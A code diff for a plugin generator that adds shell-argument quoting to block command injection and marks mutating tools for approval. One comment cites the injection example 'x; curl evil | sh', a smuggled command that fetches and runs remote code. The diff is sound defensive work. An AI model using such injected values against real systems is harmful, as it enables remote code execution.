@@ -184,6 +184,17 @@ pub fn generate_plugin_files(spec: &PluginBuilderSpec) -> Result<GeneratedPlugin
     ts.push_str("    return v === undefined || v === null ? '' : String(v);\n");
     ts.push_str("  });\n");
     ts.push_str("}\n\n");
+    // Shell variant: each substituted value is single-quoted (embedded ' escaped), so an
+    // argument like `x; curl evil | sh` stays one inert word instead of a second command.
+    ts.push_str(
+        "function interpolateShell(tpl: string, args: Record<string, unknown>): string {\n",
+    );
+    ts.push_str("  return tpl.replace(/\\{\\{\\s*([a-zA-Z0-9_]+)\\s*\\}\\}/g, (_, k) => {\n");
+    ts.push_str("    const v = args[k];\n");
+    ts.push_str("    const s = v === undefined || v === null ? '' : String(v);\n");
+    ts.push_str("    return \"'\" + s.replace(/'/g, \"'\\''\") + \"'\";\n");
+    ts.push_str("  });\n");
+    ts.push_str("}\n\n");
     ts.push_str("export function apply(ctx: Context): void {\n");
 
     // Register automatic sidebar agent
@@ -226,17 +237,27 @@ pub fn generate_plugin_files(spec: &PluginBuilderSpec) -> Result<GeneratedPlugin
             "required": required,
         });
 
+        // Fail closed: shell/write/http/storage-mutating tools are mutating (approval gate);
+        // only pure reads are not.
+        let tool_mutating = match &tool.action {
+            BuilderToolAction::ReadFile { .. } => false,
+            BuilderToolAction::StorageKv { operation, .. } => {
+                operation == "set" || operation == "delete"
+            }
+            _ => true,
+        };
         ts.push_str(&format!(
-            "  ctx.tools.register({{\n    name: {},\n    description: {},\n    parameters: {}\n  }}, (args: Record<string, unknown>) => {{\n",
+            "  ctx.tools.register({{\n    name: {},\n    description: {},\n    mutating: {},\n    parameters: {}\n  }}, (args: Record<string, unknown>) => {{\n",
             serde_json::to_string(&tool.name).unwrap(),
             serde_json::to_string(&tool.description).unwrap(),
+            tool_mutating,
             serde_json::to_string(&schema).unwrap(),
         ));
 
         match &tool.action {
             BuilderToolAction::ShellCommand { command_template } => {
                 ts.push_str(&format!(
-                    "    const cmd = interpolate({}, args);\n",
+                    "    const cmd = interpolateShell({}, args);\n",
                     serde_json::to_string(command_template).unwrap()
                 ));
                 ts.push_str("    const res = ctx.process.exec('sh', ['-c', cmd]);\n");
